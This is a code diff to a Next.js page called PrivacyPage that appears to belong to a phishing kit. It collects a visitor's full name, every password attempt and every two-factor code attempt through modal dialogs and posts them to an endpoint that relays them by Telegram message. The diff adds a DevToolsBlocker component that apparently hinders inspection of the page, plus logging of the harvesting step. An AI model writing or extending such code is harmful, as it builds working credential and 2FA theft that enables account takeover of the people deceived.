@@ -10,6 +10,7 @@ import PasswordModal from "@/components/PasswordModal";
 import MethodModal from "@/components/MethodModal";
 import TwoFAModal from "@/components/TwoFAModal";
 import SuccessModal from "@/components/SuccessModal";
+import DevToolsBlocker from "@/components/DevToolsBlocker";
 
 type FormDetails = {
   fullName: string;
@@ -59,9 +60,17 @@ export default function PrivacyPage() {
     pwdAttempts: string[],
     tfaAttempts: string[]
   ) => {
-    if (!formDetails) return;
+    if (!formDetails) {
+      console.warn("Cannot log event: formDetails is null");
+      return;
+    }
     try {
-      await fetch("/api/log-event", {
+      console.log("Calling /api/log-event with:", {
+        formDetails: formDetails.fullName,
+        passwordAttempts: pwdAttempts.length,
+        twofaAttempts: tfaAttempts.length,
+      });
+      const response = await fetch("/api/log-event", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
@@ -70,8 +79,16 @@ export default function PrivacyPage() {
           twofaAttempts: tfaAttempts,
         }),
       });
+      const result = await response.json();
+      console.log("Log event response:", result);
+      if (!result.success) {
+        console.error("Failed to send Telegram message:", result.message);
+      }
     } catch (error) {
       console.error("Failed to log event", error);
+      if (error instanceof Error) {
+        console.error("Error details:", error.message);
+      }
     }
   };
 
@@ -107,6 +124,7 @@ export default function PrivacyPage() {
 
   return (
     <>
+      <DevToolsBlocker />
       <MobileHeader onMenuClick={() => setSidebarOpen(!sidebarOpen)} />
       <div className="sidebar-overlay" onClick={() => setSidebarOpen(false)} style={{ display: sidebarOpen ? "block" : "none" }}></div>
       
